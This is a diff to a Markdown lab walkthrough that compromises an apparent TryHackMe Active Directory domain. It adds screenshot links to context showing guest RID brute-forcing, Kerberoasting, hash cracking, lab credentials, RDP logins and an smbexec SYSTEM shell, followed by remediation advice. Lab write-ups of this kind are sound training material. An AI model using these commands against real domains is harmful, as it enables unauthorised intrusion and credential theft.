@@ -63,6 +63,15 @@ PORT     STATE SERVICE           REASON          VERSION
 | ssl-cert: Subject: commonName=ad.thm.local
 ```
 
+#### 📸 Proof of Concept (PoC):
+
+ ![Nmap Scan](./PoC/nmap.png)
+
+ ![Nmap Scan](./PoC/nmap.png)
+ 
+ ![Nmap Scan](./PoC/nmap.png)
+
+
 
 * **Findings:** The domain name is `thm.local`, and the Domain Controller is `ad.thm.local`.
 * Enumerate valid domain users (`users.txt`) via SMB RID brute-forcing using Guest access:
@@ -75,7 +84,6 @@ nxc smb 10.49.130.208 -u 'guest' -p '' --rid-brute
 nano /etc/hosts
 cat /etc/hosts
 ```
-
 * Enumerate accessible SMB shares and verify anonymous/Guest LDAP binding:
 ```bash
 nxc smb ad.thm.local -u 'guest' -p '' --shares
@@ -83,6 +91,17 @@ nxc ldap ad.thm.local -u 'guest' -p ''
 ```
 
 ---
+#### 📸 Proof of Concept (PoC):
+
+![SMB RID Brute-Force](./PoC/smb_rid_brute.png)
+
+![Edit /etc/hosts using nano](./PoC/nano_etc_hosts.png)
+
+![SMB Share Enumeration via Guest](./PoC/nxc_smb_guest_shares.png)
+
+![LDAP Anonymous/Guest Bind Check](./PoC/nxc_ldap_guest_bind.png)
+
+
 
 ### 2. Initial Access (Kerberoasting & Password Spraying)
 Perform **Kerberoasting** using the Guest account to request Service Principal Name (SPN) tickets and extract hashes:
@@ -100,7 +119,6 @@ john kerberoastables.txt --wordlist=/usr/share/wordlists/rockyou.txt
 john --show kerberoastables.txt
 ```
 
-
 * Crack the retrieved hash using `John the Ripper` or `Hashcat` to recover the credentials for `CODY_ROY`:
   * **Username:** `CODY_ROY`
   * **Password:** `MKO)mko0`
@@ -110,6 +128,17 @@ john --show kerberoastables.txt
 ```bash
 nxc ldap ad.thm.local -u 'cody_roy' -p 'MKO)mko0' --users | grep "LDAP" | awk '{print \$5}' | grep -v "Share" | grep -v "Permissions" | grep -v -- "---" > users.txt
 ```
+
+
+#### 📸 Proof of Concept (PoC):
+
+![Kerberoasting via Guest Account](./PoC/nxc_ldap_kerberoasting.png)
+
+![Kerberoasting Hash Cracked via John the Ripper](PoC/kerberoasting_hash_cracked.png)
+
+![LDAP Domain User Enumeration using NetExec](PoC/ldap_user_enumeration.png)
+
+
 ### 4. Lateral Movement & Domain Admin Access (RDP to Domain Admin)
 Install `xFreeRDP` (if not already installed) and log into the target machine via RDP using `jerri_lancaster`'s credentials:
 ```bash
@@ -125,17 +154,20 @@ smbexec.py 'THM.LOCAL/SANFORD_DAUGHERTY:RESET_ASAP123@ad.thm.local'
 type C:\Users\Administrator\Desktop\flag.txt.txt
 ```
 
+---
 
+#### 📸 Proof of Concept (PoC):
+
+![Establishing RDP Session using xfreerdp](PoC/rdp_access_jerri_lancaster.png)
+
+Figure X: Connecting to the target host via RDP using xfreerdp with valid credentials for user jerri_lancaster.
+
+![SYSTEM Shell via smbexec and Root Flag](PoC/smbexec_admin_flag.png)
+
+Figure X: Gaining semi-interactive SYSTEM shell via Impacket's smbexec.py and retrieving the Administrator flag.
 
 ---
 
-## 📸 Proof of Concept (PoC Screenshots)
-*(Place your screenshots inside a `PoC` directory in your repository and update the filenames below)*
-* ![Nmap Scan](./PoC/nmap.png)
-* ![BloodHound Path](./PoC/bloodhound.png)
-* ![Root Flag](./PoC/flag.png)
-
----
 
 ## 🛡️ Remediation
 * **Disable Guest & Anonymous Access:** Restrict anonymous LDAP binds and disable SMB Guest authentication across the domain.
